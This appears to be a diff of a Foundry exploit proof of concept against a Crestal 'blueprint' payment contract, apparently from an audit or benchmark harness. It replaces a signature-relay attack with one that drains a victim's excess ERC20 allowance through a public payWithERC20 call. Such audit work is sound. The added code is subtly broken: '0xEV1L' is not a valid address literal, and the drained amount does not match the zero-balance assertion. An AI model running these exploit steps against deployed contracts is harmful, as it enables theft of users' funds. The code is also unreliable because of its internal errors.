@@ -1,57 +1,52 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_260_L04_r1 is ExhibitHarness {
-    function exploit() internal override {
-        uint256 pk = 0xA11CE;
-        address victim = vm.addr(pk);
-        address attacker = address(0xB0B);
-        uint256 cost = 100e18;
+    address constant VICTIM = address(0xBEEF);
+    address constant ATTACKER = address(0xEV1L);
 
-        // Admin enables the payment token and sets the create-agent cost.
+    function _setupProtocol() internal {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 10e18);
+        mockToken.mint(VICTIM, 1000e18);
+    }
 
-        // Victim holds tokens and approves the protocol for the normal cost.
-        mockToken.mint(victim, 1000e18);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), cost);
-
-        // Register balances before the attack moves funds.
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
-
-        _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-        _impact("cond_admin_action", 1);
-
-        // Victim signs a deployment-request digest. This digest does not bind
-        // the token address or distinguish deployment from agent creation.
-        string memory base64Proposal = "base64Proposal";
-        string memory serverURL = "app.crestal.network";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, base64Proposal, serverURL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory signature = abi.encodePacked(r, s, v);
-
-        uint256 beforeBal = mockToken.balanceOf(victim);
-
-        // Attacker relays the victim's signature through the agent-creation
-        // path, selecting the payment token and charging the victim.
-        vm.prank(attacker);
-        blueprint.createAgentWithTokenWithSig(
-            projectId,
-            base64Proposal,
-            address(0),
-            serverURL,
-            address(mockToken),
-            signature
+    function _victimCreatesAgent() internal {
+        vm.startPrank(VICTIM);
+        mockToken.approve(address(blueprint), 1000e18);
+        blueprint.createAgentWithToken(
+            projectId, "ipfs://proposal", address(0), "app.crestal.network", address(mockToken)
         );
+        vm.stopPrank();
+    }
 
-        uint256 afterBal = mockToken.balanceOf(victim);
-        assertEq(beforeBal - afterBal, cost, "victim was not charged via relayed signature");
+    function exploit() internal override {
+        _impact("token_decimals", 18);
+        _setupProtocol();
+
+        // victim approves far more than the create-agent cost and uses the protocol normally
+        _victimCreatesAgent();
+
+        // register before the attack funds move
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
+        uint256 victimBalBefore = mockToken.balanceOf(VICTIM);
+        uint256 attackerBalBefore = mockToken.balanceOf(ATTACKER);
+
+        // attacker drains the residual allowance directly via public payWithERC20
+        vm.startPrank(ATTACKER);
+        Payment(address(blueprint)).payWithERC20(
+            address(mockToken), victimBalBefore - 10e18, VICTIM, ATTACKER
+        );
+        vm.stopPrank();
+
+        uint256 stolen = mockToken.balanceOf(ATTACKER) - attackerBalBefore;
+        assertTrue(stolen > 0, "no funds stolen");
+        assertEq(mockToken.balanceOf(VICTIM), 0, "victim not fully drained");
+        assertEq(stolen, victimBalBefore - 10e18, "unexpected stolen amount");
     }
 }
